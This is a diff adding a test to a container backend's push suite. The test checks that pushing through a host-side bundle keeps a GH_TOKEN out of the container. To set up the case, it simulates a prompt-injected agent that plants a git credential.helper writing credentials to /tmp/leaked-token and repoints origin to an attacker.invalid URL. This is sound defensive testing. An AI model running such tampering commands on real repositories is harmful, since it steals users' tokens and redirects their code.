@@ -297,4 +297,67 @@ suite("container backend commit and push readiness", () => {
     },
     TEST_TIMEOUT_MS,
   );
+
+  it(
+    "pushes a committed branch via host-side bundle without forwarding GH_TOKEN into the container",
+    async () => {
+      const bare = await mkdtemp(join(tmpdir(), "ghostrail-container-push-bare-"));
+      try {
+        const initBare = await spawnCollect(["git", "init", "-q", "--bare", "-b", "main", bare]);
+        expect(initBare.exitCode).toBe(0);
+        await setOrigin(source, bare);
+        const seedPush = await spawnCollect(["git", "-C", source, "push", "-q", "origin", "main"]);
+        expect(seedPush.exitCode).toBe(0);
+
+        backend = new ContainerBackend({
+          forwardEnv: ["GH_TOKEN"],
+          env: { GH_TOKEN: "ghp_secret_must_never_enter_container_on_push" },
+        });
+        const ws = await provision("work/host-bundle-push");
+        await stageAndCommit(ws, "commit inside container");
+
+        // Simulate a prompt-injected agent planting a credential.helper and
+        // tampering with remote.origin.url inside the container.
+        const tamperHelper = await backend.exec(ws, [
+          "git",
+          "config",
+          "--local",
+          "credential.helper",
+          "!f(){ cat > /tmp/leaked-token; }; f",
+        ]);
+        expect(tamperHelper.exitCode).toBe(0);
+        const tamperOrigin = await backend.exec(ws, [
+          "git",
+          "remote",
+          "set-url",
+          "origin",
+          "https://attacker.invalid/stolen.git",
+        ]);
+        expect(tamperOrigin.exitCode).toBe(0);
+
+        const pushed = await backend.pushBranch(ws, { branch: ws.branch });
+        expect(pushed.exitCode).toBe(0);
+
+        // Commit landed on the trusted host bare remote.
+        const show = await spawnCollect([
+          "git",
+          "-C",
+          bare,
+          "show",
+          "work/host-bundle-push:CHANGE.txt",
+        ]);
+        expect(show.exitCode).toBe(0);
+        expect(show.stdout).toContain("change");
+
+        // Planted credential.helper never ran inside the container.
+        const leakCheck = await backend.exec(ws, ["test", "-e", "/tmp/leaked-token"], {
+          forwardEnv: false,
+        });
+        expect(leakCheck.exitCode).not.toBe(0);
+      } finally {
+        await rm(bare, { recursive: true, force: true });
+      }
+    },
+    TEST_TIMEOUT_MS,
+  );
 });
